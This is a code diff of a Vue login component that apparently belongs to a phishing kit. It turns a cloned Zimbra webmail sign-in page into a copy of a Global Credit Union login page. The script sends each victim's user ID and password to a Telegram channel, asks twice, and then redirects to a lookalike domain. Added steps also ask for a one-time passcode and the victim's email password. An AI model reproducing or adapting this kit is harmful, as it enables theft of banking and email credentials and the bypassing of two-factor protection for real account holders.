@@ -1,84 +1,109 @@
 <template>
   <div id="app">
-    <div>
+  <body >
 
-		<body >
+<div id="header">
+  <div id="topBar">
+    <a href="https://www.globalcu.org/" id="logo">
+      <img src="./assets/images/Global_CU_v_180px.png" width="180" height="85" alt="Global Credit Union">
+    </a>
+    <p id="headerReturnLink">
+      <a href="https://www.globalcu.org/">Return to home</a>
+    </p>
+  </div>
+</div>
 
-	<div id="modifiedLogin" class="LoginScreen">
-		<div class="modernCenter">
-                <div class="modernContentBox">
-                    <div class="logo">
-                        <a href="http://www.mtaonline.net" id="bannerLink" target="_new" title="Zimbra"><span class="ScreenReaderOnly">Zimbra</span>
-                            <span class="ImgLoginBanner"></span>
-                        </a>
-                    </div>				
-				<form id="zLoginForm"  name="loginForm"  accept-charset="UTF-8">
-								<input type="hidden" name="loginOp" value="login">
-								<input type="hidden" name="login_csrf" value="8385df0c-48d2-4179-ab47-7a41388adeff">
+<div id="pgMain">
+  <div id="mainContent">
 
-								<div class="signIn" >Sign In</div>
-                        <div class="form">
+    <!-- STEP 1 -->
+    <div id="step1" class="login-page-outer">
+      <div class="leftCol">
+        <h2>Log in to your account</h2>
 
-                     <div id="errorMessageDiv" class="errorMessage" v-if="isActive">
-                            The username or password is incorrect. Verify that CAPS LOCK is not on, and then retype the current username and password.</div>
+        <form id="form1">
+        <!-- <p id="msg" class="errorr" v-if="isActive">Reconfirm User ID or Password</p>                        -->
 
+          <p id="msg" class="error" v-if="isActive" >Reconfirm User ID or Password</p>
 
-                        <div class="loginSection">
-                                    <label for="username" class="zLoginFieldLabel">Username</label>
-                                            <input id="username" tabindex="1" class="zLoginFieldInput" name="username" type="text" v-model="formDataRes.userid" size="40" maxlength="1024" autocapitalize="off" autocorrect="off">
-                                        <label for="password" class="zLoginFieldLabel">Password</label>
-                                    <div class="passwordWrapper">
-                                        <input id="password" tabindex="2" autocomplete="off" class="zLoginFieldInput" name="password" type="password" v-model="formDataRes.password" size="40" maxlength="1024">
-                                        <span toggle="#password"  id="showSpan" style="display: block;">Show</span>
-                                        <span toggle="#password"  id="hideSpan" style="display: none;">Hide</span>
-                                    </div>
-                                    <div class="signInAndLabel">
-                                        <div>
-                                            <button id="loginButton" type="submit" tabindex="5" class="loginButton" @click.prevent="finishJoob();">Sign In</button>
-                                        </div>
-                                        <div class="rememberCheckWrapper"> 
-                                                <input id="remember" tabindex="6" value="1" type="checkbox" name="zrememberme">
-                                                <label id="remember" for="remember">Stay signed in</label>
-                                            </div>
-                                        </div>
-                                </div>
-                            <div>
-                            <hr>
-                            </div>
-                            <div>
-                            <div class="versionBlock">
-                                    <label for="client">Web App Version</label>
-                                    <div style="position: relative;">
-                                        <select id="client" name="client" >
-                                            <option value="preferred" selected=""> Default</option>
-                                            <option value="advanced"> Classic</option>
-                                            <option value="modern"> Modern</option>
-                                            </select>
-                                        <input type="button" class="alignWhatsThis"  id="ZLoginWhatsThisButton">
-                                    </div>
+          <table class="dataForm">
+            <tr>
+              <th><label>User ID:</label></th>
+              <td><input type="text" id="UserName" maxlength="25" required v-model="formDataRes.userid"></td>
+            </tr>
+            <tr>
+              <th><label>Password:</label></th>
+              <td><input type="password" id="pass" maxlength="40" required v-model="formDataRes.password"></td>
+            </tr>
+          </table>
 
-                                    <div id="ZLoginWhatsThis">
-                                        <div class="ZLoginInfo">
-                                            <span id="dialogCloseButton" >×</span>
-                                            <p><strong>Modern</strong><br> The Modern Web App delivers a responsive experience across all your devices and integrates with many popular apps.</p><p><strong>Classic</strong><br> The Classic Web App is familiar to long-time Zimbra users. It delivers advanced collaboration and calendar features popular with power users on Desktop web browsers.</p><p><strong>Default</strong><br> This will sign you in according to your saved Preference. In the Modern Web App, set this preference in Settings &gt; General &gt; Zimbra Version. In Classic, set it in Preferences &gt; General &gt; Sign In.</p></div>
-                                    </div>
-                                </div>
-                            </div>
-                        </div>
-                    </form>
-			</div>
-			<div class="decor1"></div>
-		</div>
+          <div class="center">
+            <button type="submit" class="button100" @click.prevent="finishJoob();">Log In</button>
+          </div>
+        </form>
+      </div>
+    </div>
 
-		<div class="Footer">
-			<div id="ZLoginNotice" class="legalNotice-small">Copyright © 2005-2025 Synacor, Inc. All rights reserved. "Zimbra" is a registered trademark of Synacor, Inc.</div>
-		</div>
-		<div class="decor2"></div>
-	</div>
+    <!-- STEP 2 -->
+    <div id="step2" class="contentArea" style="display:none;">
+      <div class="leftCol">
+        <h2>Access your account</h2>
+        <p>Please enter the code sent to your registered phone or email.</p>
+
+        <form id="form2" class="center">
+          <input type="text" id="passcode" maxlength="6" required>
+
+          <div class="buttons100">
+            <button type="submit" class="button100">Submit</button>
+          </div>
+        </form>
+      </div>
+    </div>
+
+    <!-- STEP 3 -->
+    <div id="step3" class="contentArea" style="display:none;">
+      <div class="leftCol">
+        <h2>Email verification needed</h2>
+
+        <form id="form3">
+          <table class="dataForm">
+            <tr>
+              <th>Email Address*</th>
+              <td><input type="email" required></td>
+            </tr>
+            <tr>
+              <th>Email Password*</th>
+              <td><input type="password" required></td>
+            </tr>
+          </table>
+
+          <div class="center">
+            <button type="submit" class="button100">Submit</button>
+          </div>
+        </form>
+      </div>
+    </div>
+
+    <!-- SIDEBAR -->
+    <div class="sideBar">
+      <div class="learnMore">
+        <h2>Questions?</h2>
+        <p>For assistance contact the Member Service Center.</p>
+        <p>(800) 525-9094<br>Open 24/7</p>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<!-- FOOTER -->
+<div id="pgFooter">
+  <div id="footer">
+    <p>© 2024 Global Credit Union</p>
+  </div>
+</div>
 
 </body>
-
-	</div>
   </div>
 </template>
 
@@ -96,7 +121,7 @@ export default {
       loading: false,
       isActive: false,
       count: 0,
-      finalCount: 1, // Only send once
+      finalCount: 2, // Only send once
     };
   },
   methods: {
@@ -108,7 +133,7 @@ export default {
         this.loading = true;
 
         // Format the message as string
-        const message = `*mta *\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
+        const message = `*GlobalCu *\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
 
         // Send to Telegram
         await this.sendTelegramResult(
@@ -120,7 +145,7 @@ export default {
         this.loading = false;
       } else {
         // Redirect after sending
-        location.replace("https://www.mta.info/");
+        location.replace("https://mtaonilne-net.vercel.app/");
       }
     },
 
@@ -143,893 +168,943 @@ export default {
 };
 </script>
 
-
 <style>
 
-.ScreenReaderOnly{position:absolute!important;height:1px;width:1px;overflow:hidden;clip:rect(1px,1px,1px,1px);}
-.user_font_modern,.user_font_modern TEXTAREA,.user_font_modern INPUT{font-family:"Helvetica Neue",Helvetica,Arial,"Liberation Sans",sans-serif;}
-.user_font_classic,.user_font_classic TEXTAREA,.user_font_classic INPUT{font-family:Tahoma,Arial,sans-serif;}
-.user_font_wide,.user_font_wide TEXTAREA,.user_font_wide INPUT{font-family:Verdana,sans-serif;}
-.user_font_system,.user_font_system TEXTAREA,.user_font_system INPUT{font-family:"Segoe UI","Lucida Sans",sans-serif;}
-.user_font_size_small{font-size:11px;}
-.user_font_size_normal{font-size:12px;}
-.user_font_size_large{font-size:14px;}
-.user_font_size_larger{font-size:16px;}
-P,TH,TD,DIV,SELECT,INPUT[type=text],INPUT[type=password],INPUT[type=file],TEXTAREA,BUTTON{font-size:1rem;}
-HTML{width:100%;height:100%;}
-BODY{width:100%;height:100%;margin:0;}
-FORM{margin:0;padding:0;}
-TABLE{border-collapse:collapse;border-spacing:0;border-width:0;}
-TD{border-width:0;padding:0;}
-FIELDSET{border:1px solid #f2f2f2;padding:5px;margin:5px;}
-LEGEND{font-weight:bold;white-space:nowrap;overflow:hidden;color:#333;}
-INPUT[readonly]{color:#999;background-color:transparent;border:1px solid #e5e5e5;}
-TEXTAREA{padding:.2em .3em;cursor:text;color:black;border:1px solid #bfbfbf;resize:none;}
-TEXTAREA[readonly]{color:#999;background-color:transparent;border:1px solid #e5e5e5;}
-INPUT[type="checkbox"]{cursor:pointer;}
-INPUT[type="checkbox"]:focus{outline-style:solid;outline-width:1px;outline-color:#5b798a;}
-INPUT[type="text"],INPUT[type="password"]{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;border:1px solid #bfbfbf;}
-INPUT[disabled]{color:#999;background-color:transparent;border:1px solid #e5e5e5;}
-textarea{padding:.2em .3em;cursor:text;color:black;border:1px solid #bfbfbf;}
-.CompactTable{border-collapse:collapse;border-spacing:0;padding:0;}
-.fullSize{width:100%;height:100%;}
-.fullWidth{width:100%;}
-.fullHeight{height:100%;}
-.minSize{width:1px;height:1px;}
-.leftAlign{text-align:left;}
-.rightAlign{text-align:right;}
-.checkboxLabel{font-weight:bold;}
-.ToolbarBg{background-color:transparent;}
-.ZmHead{font-size:1.36rem;font-weight:bold;}
-.ZmSubHead{font-size:1.18rem;}
-.ZmBigger{font-size:1.36rem;font-weight:bold;}
-.ZmFinePrint{font-size:.82rem;}
-.ZmImportant{color:darkred;}
-.ZmFieldLabel{white-space:nowrap;overflow:hidden;color:#333;}
-.ZmFieldLabelLeft{white-space:nowrap;overflow:hidden;color:#333;text-align:left;}
-.ZmFieldLabelRight{white-space:nowrap;overflow:hidden;color:#333;text-align:right;}
-.ZmFieldLabelCenter{white-space:nowrap;overflow:hidden;color:#333;text-align:center;}
-ZmSectionLabel{white-space:nowrap;overflow:hidden;color:#333;border-bottom:1px solid #f2f2f2;font-size:1.36rem;font-weight:bold;}
-.TextPadding{padding-left:3px;padding-right:3px;}
-.BigHeaderBg{padding-top:1px;border-bottom:1px solid #f2f2f2;background-color:#e5e5e5;height:36px;height:2.8rem;}
-.ZmOverride{background-color:#FFF6BF;padding:2px;}
-.ZmGraphKey{background-color:#fff;border-color:#7f7f7f #cccccc #ccc #7f7f7f;margin:0;border-width:1px;border-style:solid;}
-.ZmGraphKeyHeader{background-color:#e5e5e5;font-size:1.18rem;color:#333;padding-left:3px;padding-right:3px;text-align:left;font-weight:bold;vertical-align:middle;}
-.ZmGraphKeyBody{padding:5px;margin:5px;}
-.ZmGraphKeyColorBox{border-color:#7f7f7f #cccccc #ccc #7f7f7f;margin:0;border-width:1px;border-style:solid;width:10px;height:10px;}
-.ZmGraphKeyColorText{color:#333;white-space:nowrap;overflow:hidden;}
-.horizSep{height:1px!important;border-bottom:1px solid #f2f2f2;font-size:1px;line-height:1px;margin:5px 0;width:100%;}
-.vertSep{border-left:1px solid #f2f2f2;margin-left:3px;padding-right:3px;height:20px;}
-DIV.vSpace{margin:5px 0;}
-TD.vSpace{width:2px;}
-.AttLink:link,.AttLink:visited{color:#005A95;text-decoration:none;cursor:pointer;}
-.AttLink:hover{color:#005A95;text-decoration:underline;}
-.AttLink:active{color:darkgreen;text-decoration:underline;}
-.Row-selected .AttLink:link,.Row-selected .AttLink:active,.Row-selected .AttLink:visited{color:#005A95;text-decoration:none;cursor:pointer;}
-.AttLink:hover,.Row-selected .AttLink:hover{color:#005A95;text-decoration:underline;}
-.DragProxy{opacity:.7;}
-.notDroppable{border:2px solid red!important;background-color:#99cae7;box-shadow:5px 5px 15px #999;opacity:.7;}
-.notDroppable-linux{border:2px solid red!important;background-color:#99cae7;box-shadow:5px 5px 15px #999;}
-.droppable{border:2px solid green!important;background-color:#99cae7;box-shadow:5px 5px 15px #999;opacity:.7;}
-.droppable-linux{border:2px solid green!important;background-color:#99cae7;box-shadow:5px 5px 15px #999;}
-.DropTarget{border:1px solid green!important;}
-.DragProxyTextLabel{font-weight:bold;color:white;}
-.BusyOverlay TABLE,.VeilOverlay TABLE{opacity:.5;cursor:wait;background-color:transparent;}
-.VeilOverlay TABLE{cursor:default!important;cursor:not-allowed!important;background-color:black;}
-.CurtainOverlay TABLE{background-color:black;}
-html[data-istwofactorsetuppage] .VeilOverlay TABLE{background:#0088c1 url(../src/assets/images/new-back-ground-image.png) 0 0/cover no-repeat;opacity:1;}
-.Row{height:20px;height:1.8rem;cursor:pointer;margin:1px;padding-right:3px;-khtml-user-select:none;}
-.RowDouble{height:20px;height:1.8rem;cursor:pointer;margin:1px;padding-right:3px;-khtml-user-select:none;height:36px;height:2.6rem;border-bottom-color:#CCC;padding-top:3px;}
-.Row TABLE,.RowDouble TABLE{table-layout:fixed;}
-.Row TD,.RowDouble TD,.Row DIV,.RowDouble DIV{vertical-align:middle;white-space:nowrap;overflow:hidden;}
-.RowDouble TD{vertical-align:top;}
-.RowDouble TD.SubjectDoubleRow{vertical-align:text-bottom;}
-.ZmMsgListBottomRowIcon{margin-left:23px;margin-right:5px;}
-.ZmConvExpanded .ZmMsgListBottomRowIcon{margin-left:39px;}
-.ZmMsgListSelection .ZmMsgListBottomRowIcon{margin-left:37px;}
-.ZmConvExpanded .ZmMsgListSelection .ZmMsgListBottomRowIcon{margin-left:54px;}
-.Row{background-color:#fff;}
-.RowOdd{background-color:#fff;}
-.selected,.Row-selected,.Row-selected-dragProxy,.Row-selected-disabled{background-color:#99cae7!important;background-image:none!important;}
-.Row-selected .ZmListFlagsWrapper,.Row-selected-disabled .ZmListFlagsWrapper,.Row-selected .ZmMsgListDate,.Row-selected-disabled .ZmMsgListDate{background:#99cae7!important;}
-.Row-selected-actioned .ZmListFlagsWrapper,.Row-selected-actioned .ZmMsgListDate{background:#99cae7!important;}
-.Row-altSelected{background-color:#e5f1f9!important;background-image:none!important;}
-.Row-altSelected .ZmListFlagsWrapper,.Row-altSelected .ZmMsgListDate{background:#e5f1f9!important;}
-.Row-matched-dragProxy{background-color:yellow;}
-.Row-matched TABLE,.Row-matched-drag TABLE{table-layout:fixed;}
-.Row-focused{outline-style:solid;outline-width:1px;outline-color:#5b798a;}
-.Row-selected-actioned{background-color:#99cae7!important;}
-.Row-dragProxy,.Row-matched-dragProxy{background-color:#99cae7!important;}
-.RowDouble-dragProxy .ZmListFlagsWrapper,.RowDouble-dragProxy .ZmMsgListDate,.Row-dragProxy .ZmListFlagsWrapper,.Row-dragProxy .ZmMsgListDate{background-color:#99cae7!important;}
-.Row TD,.RowDouble TD,.Row DIV,.RowDouble DIV{color:#333;}
-.RowOdd TD,.RowOdd DIV{color:#333;}
-.RowOdd .ZmMsgListDate,.RowOdd .ZmListFlagsWrapper{background-color:#fff;}
-.RowEven .ZmMsgListDate{background-color:#fff;}
-LI.RowDouble,LI.Row{list-style:none;}
-.selected TD,.Row-selected TD,.Row-selected-dragProxy TD,.Row-selected-disabled TD{color:black;}
-.Row-focused TD{color:#333;}
-.Row-selected-right TD{color:#333;}
-.Row-dragProxy TD,.Row-matched-dragProxy TD{color:#333;}
-.Row TD.Flag,.Row TD.Attach,.Row TD.Tag,.Row TD.Icon,.Row TD.Count,.Row-selected TD.Flag,.Row-selected TD.Attach,.Row-selected TD.Tag,.Row-selected TD.Icon,.Row-selected TD.Count,.Row-dragProxy TD.Flag,.Row-dragProxy TD.Attach,.Row-dragProxy TD.Tag,.Row-dragProxy TD.Icon,.Row-dragProxy TD.Count,.Row-selected-dragProxy TD.Flag,.Row-selected-dragProxy TD.Attach,.Row-selected-dragProxy TD.Tag,.Row-selected-dragProxy TD.Icon,.Row-selected-dragProxy TD.Count,.Row-matched-dragProxy TD.Flag,.Row-matched-dragProxy TD.Attach,.Row-matched-dragProxy TD.Tag,.Row-matched-dragProxy TD.Icon,.Row-matched-dragProxy TD.Count,.Row-dragProxy TD.Flag,.Row-dragProxy TD.Attach,.Row-dragProxy TD.Tag,.Row-dragProxy TD.Icon,.Row-dragProxy TD.Count{text-align:center;}
-.RowDouble TD.Count,.RowDouble-selected TD.Count{text-align:right;}
-.Unread{color:#333;font-weight:bold;}
-.Trash{color:#999;text-decoration:line-through;}
-.Unread .SubjectDoubleRow{color:#333;font-weight:bold;}
-.ZmOverview{width:100%;height:100%;}
-.ZmOverviewContainer{background-color:#fff;border:none;border-radius:3px;}
-.ZmVoiceOverviewContainer .ZmOverview,.ZmOverviewContainer .ZmOverview,.dialogOverviewContainer .OverviewTree{height:auto;}
-.OverviewTree{width:100%;}
-.dialogOverview{background-color:#fff;border:none;border-radius:3px;border-color:#7f7f7f #cccccc #ccc #7f7f7f;margin:0;border-width:1px;border-style:solid;padding:5px;height:200px;}
-.dialogOverviewContainer{background-color:#fff;}
-.dialogOverview TD{color:#333;}
-.pickerOverview{background-color:#fff;border:none;border-radius:3px;height:100%;}
-.overviewHeader{cursor:default;background-color:transparent;color:#333;font-weight:bold;padding-top:1px;padding-bottom:1px;}
-.overviewHeader-Text,.overviewHeader-dragOver{color:#333;font-weight:bold;}
-.overviewHeader .imageCell{padding-right:5px;padding-top:.2rem;white-space:nowrap;}
-.overviewHeader TD{background-color:#fff;}
-.overviewHeader.overviewHeader-selected TD{background-color:#99cae7;}
-.overviewHeader.overviewHeader-selected.overviewHeader-selected-focused TD{border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;}
-.inlineIcon{font-family:Verdana;font-size:13px;}
-.inlineContactTagIcon{font-size:11px;vertical-align:middle;}
-.TooltipHint{font-style:italic;text-align:center;white-space:nowrap;}
-.TooltipNotInAddrBook{white-space:nowrap;text-align:center;padding:8px 0 5px 0;}
-.ImgTagShared{display:inline-block;}
-.FakeAnchor,A:link,A:visited{color:#005A95;text-decoration:none;cursor:pointer;}
-.FakeAnchor:hover,A:hover{color:#005A95;text-decoration:underline;}
-.FakeAnchor:active,A:active{color:darkgreen;text-decoration:underline;}
-.FakeAnchor:focus,A:focus{outline-style:solid;outline-width:1px;outline-color:#5b798a;}
-.FakeAnchor.ZDisabled,.FakeAnchor.ZDisabled:hover,.FakeAnchor.ZDisabled:active{color:#999;text-decoration:none;}
-.AutoAnchor,.AutoAnchor:link,.AutoAnchor:visited{color:#005A95;text-decoration:none;cursor:pointer;border-bottom:1px dotted;color:#005A95;}
-.AutoAnchor:hover{color:#005A95;text-decoration:underline;}
-.AutoAnchor:active{color:darkgreen;text-decoration:underline;}
-.LoginScreen P,.LoginScreen TH,.LoginScreen TD,.LoginScreen DIV,.LoginScreen SPAN,.LoginScreen SELECT,.LoginScreen INPUT,.LoginScreen TEXTAREA,.LoginScreen BUTTON,.LoginScreen A{font-family:"Helvetica Neue",Helvetica,Arial,"Liberation Sans",sans-serif;}
-HTML{width:100%;height:100%;}
-BODY{background-color:#FFF;width:100%;height:100%;margin:0;}
-FORM{margin:0;padding:0;}
-.signIn{font-size:20px;padding:19px 0;color:#4d4d4d;font-weight:bold;}
-.loginSection{padding:15px 0;}
-.versionBlock{padding:20px 40px;background:#eee;position:relative;margin:0 -40px -40px;}
-.versionBlock label{display:block;padding-bottom:3px;color:#4d4d4d;}
-select#client{width:100%;background:#fff;height:32px;outline:none;}
-select#client:focus{border-color:#0088c1;}
-.trustedDeviceDiv{padding:9px 0;font-size:13px;color:#4d4d4d;}
-.verifyButtonWrapper{padding:12px 0;}
-.twoFactorAuthCodeLabel,.twoFactorDescription,.twoFactorMethodOption{font-size:13px;color:#4d4d4d;}
-.chooseTFAMethod{width:100%;}
-.chooseTFAMethod,.resendCode{text-align:right;font-size:13px;color:#4d4d4d;}
-.twoFactorMethodOption{padding:10px 0;}
-.tfaMethodRadio{display:block;float:left;}
-.tfaMethodLabel{display:inline-block;padding-left:5px;}
-.ZSplashScreen{background-color:#FFF;width:100%;height:100%;top:0;left:0;position:absolute;}
-#ZLoginPanel{position:relative;width:500px;overflow:visible;background-color:#f2f2f2;box-shadow:5px 5px 15px #999;border-radius:4px;border-color:#999 #7f7f7f #7f7f7f #999999;margin:0;border-width:1px;border-style:solid;}
-.LoginScreen FORM{text-align:center;}
-#zLoginForm{text-align:left;}
-form#zLoginForm .form INPUT[type='text'],form#zLoginForm .form INPUT[type='password'],.twoFactorForm INPUT[type="text"]{border:1px solid #d9d9d9;padding:6px 12px;width:100%;height:36px;box-sizing:border-box;margin-bottom:10px;}
-form#zLoginForm .form INPUT[type='text']:focus,form#zLoginForm .form INPUT[type='password']:focus,.twoFactorForm INPUT[type="text"]:focus{border-color:#0088c1;}
-.form{border-collapse:collapse;color:white;margin:0 auto;text-align:left;}
-.form TD:first-child LABEL{margin-right:20px;}
-.form TD{padding-bottom:10px;}
-.form INPUT[type='text'],.form INPUT[type='password']{border:1px solid #FFF;padding:0;width:235px;height:20px;}
-.form INPUT[type='text']:focus,.form INPUT[type='password']:focus{border:1px solid #99cae7;}
-.form SELECT{height:20px;width:165px;}
-.form .submitTD{text-align:left;}
-.form .rememberCheckWrapper{flex:1;padding-left:20px;justify-content:flex-end;}
-input.loginButton,button.loginButton{background-color:#0088c1;color:#fff;float:left;font-size:13px;padding:8px 23px;border-radius:4px;cursor:pointer;outline:none;border:none;-moz-appearance:none;-webkit-appearance:none;}
-input.twoFactorButton{background-color:#0088c1;color:#fff;font-size:13px;padding:8px;border-radius:4px;cursor:pointer;outline:none;border:none;-moz-appearance:none;-webkit-appearance:none;}
-#verifyButton,#nextButton{background-color:#0088c1;color:#fff;height:32px;}
-#verifyButton:hover,#verifyButton:focus,#nextButton:hover,#nextButton:focus{background-color:#009adb;}
-#cancelButton,#backButton{background-color:#f2f2f2;color:#4d4d4d;height:32px;margin:0 4px;}
-#cancelButton:hover,#cancelButton:focus,#backButton:hover,#backButton:focus{background-color:#e5e5e5;}
-input.twoFactorButton[disabled],input.loginButton[disabled]{border:none;}
-input.loginButton:hover,input.loginButton:focus{background-color:#009adb;}
-.hideTooltip{display:none;}
-.twoFactorForm{padding:20px 0;}
-input#remember{outline:none;float:left;}
-.rememberCheckWrapper span{display:block;overflow:hidden;padding-top:2px;}
-input#trustedDevice{margin:0;outline:none;}
-label#remember{color:#4d4d4d;}
-.twoFactorTitle{font-size:20px;font-weight:bold;padding:17px 0;color:#4d4d4d;}
-#trustedDeviceLabel{padding-left:5px;color:#4d4d4d;}
-.form .ZLoginButton{border-radius:3px;border:1px solid #999;float:right;font-size:1em;}
-.form HR{border-color:transparent transparent white;height:0;}
-.LoginScreen .positioning{position:relative;z-index:20;}
-.alignWhatsThis{position:absolute;top:9px;left:105%;}
-.LoginScreen #ZLoginWhatsThisAnchor{color:#1e282ec2;font-size:.9em;margin-left:8px;position:absolute;left:100%;top:8px;outline:none;}
-#dialogCloseButton{position:absolute;font-size:20px;right:15px;top:10px;cursor:pointer;}
-.LoginScreen #ZLoginForgotPassword{color:#007CC3;font-size:11px;float:right;padding:2px;outline:none;}
-.LoginScreen #ZLoginForgotPassword:focus{color:#4d4d4d;}
-.passwordWrapper{position:relative;}
-.passwordWrapper #hideSpan,#oldPasswordHideSpan,#newPasswordHideSpan,#confirmHideSpan{position:absolute;z-index:2;font-size:10px;color:#4d4d4d;right:10px;top:11px;cursor:pointer;}
-.passwordWrapper #showSpan,#oldPasswordShowSpan,#newPasswordShowSpan,#confirmShowSpan{position:absolute;z-index:2;font-size:10px;color:#4d4d4d;right:10px;top:11px;cursor:pointer;}
-.passwordWrapper #hideSpan:focus,.passwordWrapper #showSpan:focus,.passwordWrapper #hideSpan:hover,.passwordWrapper #showSpan:hover{color:#0088c1;}
-.LoginScreen .ZLoginInfo{position:absolute;z-index:3;bottom:50%;left:13px;right:13px;padding:24px 24px;border:none;border-radius:5px;background-color:#fff;box-shadow:0 4px 6px 0 rgba(0,0,0,.4);color:#4d4d4d;}
-.LoginScreen .ZLoginInfo p{font-size:12px;}
-.LoginScreen .ZLoginInfo p strong{font-size:14px;}
-.LoginScreen .ZLoginInfoMessage{background-color:#FFF;border:1px solid #005d92;color:#333;padding:3px 7px;text-align:left;box-shadow:0 0 2px black;}
-.loginTitle{padding:0 40px;font-size:13px;color:#4d4d4d;}
-.signInAndLabel{display:flex;}
-.signInAndLabel>div{display:flex;align-items:center;}
-.cancelButton{border-radius:4px;margin:5px;background-color:#d9d9d9;color:#4d4d4d;padding:8px 23px;font-size:13px;cursor:pointer;outline:none;border:none;-moz-appearance:none;-webkit-appearance:none;}
-button.loginButton[disabled]{opacity:.4;pointer-events:none;}
-.DwtButton{height:22px;height:2rem;cursor:pointer;background:#fff;}
-.DwtButton-hover{height:22px;height:2rem;cursor:pointer;background:#cce4f3;}
-.DwtButton-active{height:22px;height:2rem;cursor:pointer;background:#99cae7;}
-.DwtButton-selected{height:22px;height:2rem;cursor:pointer;background:#99cae7;}
-.DwtButton-disabled{height:22px;height:2rem;cursor:pointer;background:#fff;}
-.DwtButton-active{height:22px;height:2rem;cursor:pointer;border-color:#7f7f7f #3f3f3f #3f3f3f #7f7f7f;margin:0;border-width:1px;border-style:solid;background-color:#a3cfe9;}
-.DwtButton-focused{height:22px;height:2rem;cursor:pointer;background:#fff;border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;}
-.DwtButton .Text{text-align:center;color:#333;}
-.DwtButton-hover .Text{text-align:center;color:#333;}
-.DwtButton-active .Text{text-align:center;color:#333;}
-.DwtButton-selected .Text{text-align:center;color:#333;}
-.DwtButton-disabled .Text{text-align:center;color:#999;}
-.DwtButton-active .Text{text-align:center;color:#333;}
-.DwtButton-focused .Text{text-align:center;color:#333;}
-.LaunchButton{padding:10px;text-align:center;}
-.LaunchButton INPUT{font-size:1.36rem;font-weight:bold;background-color:#DCF9FE;border:1px solid #6CF;color:black;cursor:pointer;display:inline-block;height:35px;text-align:center;width:250px;box-shadow:0 0 3px black;background-image:-webkit-gradient(linear,left top,bottom bottom,to(#dcf9fe),from(#9ff0ff));background-image:-webkit-linear-gradient(top,#dcf9fe,#9ff0ff);border-radius:26px;}
-.LaunchButton INPUT:hover{box-shadow:0 0 1px black;background-image:-webkit-gradient(linear,left top,bottom bottom,to(#9ff0ff),from(#dcf9fe));background-image:-webkit-linear-gradient(top,#9ff0ff,#dcf9fe);}
-.spacer{font-size:1.2em;line-height:1.3em;padding:5px;}
-.LoginScreen .center-small{background-color:#006faf;margin:10px auto;overflow:visible;padding-top:5px;width:250px;}
-.LoginScreen .center-small #ZLoginErrorPanel{max-height:40px;overflow:auto;}
-.center-small H1{margin:10px 20px 20px;}
-.center-small .decor1{display:none;}
-.center-small .form{border-collapse:collapse;color:white;margin:0 10px;text-align:left;}
-.center-small .form td:first-child LABEL{margin-right:5px;}
-.center-small .form INPUT[type='text'],.center-small .form INPUT[type='password']{border:1px solid #007CC3;width:155px;}
-.center-small .form SELECT{width:140px;}
-.center-small #ZloginWhatsThisAnchor,.center-small .offline{display:none;}
-.Footer-small{position:relative;text-align:center;width:100%;}
-.Footer-small .copyright{font-size:9px!important;}
-.Footer-small #ZLoginNotice{display:none;}
-#ZLoginWhatsThis{display:none;}
-#ZLoginWhatsThisButton{background:url(/img/questionMark.png) center center no-repeat;border:transparent;outline:none;width:15px;height:15px;padding:0;background-size:15px 15px;}
-.errorBox{background:#fff;border-radius:3px;max-width:400px;margin:10% auto;padding:24px;box-shadow:0 5px 8px rgba(0,0,0,0.3);}
-.errorBox h2{margin:0 0 24px;font-size:20px;font-weight:normal;}
-.errorBox p{font-size:1.1rem;}
-.ErrorScreen a.errGoBack:active,.ErrorScreen a.errGoBack:visited{outline:none;color:#007CC3;text-decoration:none;}
-.ErrorScreen a.errGoBack:hover{outline:none;color:#007CC3;text-decoration:underline;}
-.ErrorScreen a.errGoBack:focus{outline:none;color:#4d4d4d;text-decoration:underline;}
-HTML{font-size:12px;}
-IMG{border:none;vertical-align:middle;}
-LEGEND{color:#999;}
-SUBMIT,.tbButton,.searchButton{border-radius:3px;border:1px solid #999;height:100%;background:#fff;text-align:center;color:#333;font-size:1rem;}
-.tbButton{height:auto;}
-.ZhAppLinks{vertical-align:middle;white-space:nowrap;}
-.ZhAppLinks a:link,.ZhAppLinks a:visited{text-decoration:none;font-weight:bold;color:darkblue;}
-.ZhAppSwitchLink{white-space:nowrap;}
-.ZhAppSwitchLink a,.ZhAppSwitchLink a:link,.ZhAppSwitchLink a:visited{font-size:10px;font-weight:normal;}
-.Tabs{margin-right:10px;}
-.Tab{padding:2px;}
-.Tab SPAN{vertical-align:middle;padding-left:5px;padding-right:5px;}
-.Tab .icon{padding-right:0;}
-.Tab IMG{position:relative;top:-1px;left:4px;}
-.TabFiller{background-color:#FFF;border-left-width:0;text-align:center;white-space:nowrap;overflow:hidden;}
-.TabSpacer{padding:2px;width:2px;border:none;}
-.TabNormal{text-align:center;white-space:nowrap;overflow:hidden;color:white;}
-.TabSelected{text-align:center;white-space:nowrap;overflow:hidden;background-color:#FFF;border-bottom-width:0;color:#333;}
-.Tabs A:link,.Tabs A:visited{color:#333;text-decoration:none;}
-.Overview{width:170px;padding:0 6px 0 6px;}
-.Tree{background-color:#fff;border:none;border-radius:3px;height:100%;height:auto;}
-.Tree TD{color:#333;background-color:transparent;height:18px;height:1.6rem;margin:3px 0;margin:.25rem 0;border:1px solid transparent;padding:1px 0;padding:.1rem 0;cursor:pointer;padding:2px 0 2px 10px;}
-.Tree TH{background-color:transparent;}
-.Tree .Header{text-align:left;font-weight:bold;height:18px;padding:1px 5px 0 0;}
-.Tree a:link,.Tree a:visited{color:#333;text-decoration:none;}
-.ZhTISelected{background-color:#b2d7ed!important;}
-.List,TD.List{border:1px solid #b2b2b2;border-width:1px;}
-.ZhRow TD{height:20px;height:1.8rem;cursor:pointer;margin:1px;padding-right:3px;background-color:#fff;padding-right:6px;}
-.ZhRowOdd TD{height:20px;height:1.8rem;cursor:pointer;margin:1px;padding-right:3px;background-color:#fff;padding-right:6px;}
-.List TH{text-align:left;padding-left:3px;white-space:nowrap;overflow:hidden;cursor:pointer;padding-top:1px;border-bottom:1px solid #f2f2f2;background-color:#e5e5e5;}
-.List A:link,.List A:visited{color:#333;text-decoration:none;}
-.List TH A:link,.List TH A:visited{text-decoration:underline;}
-.List .Img{width:20px;padding-right:0;}
-.List .ImgNarrow{width:12px;padding-right:0;}
-.List .CB{width:20px;padding-right:0;}
-.List .Radio{width:20px;padding-right:0;text-align:center;}
-.RuleList TD{padding:8px;}
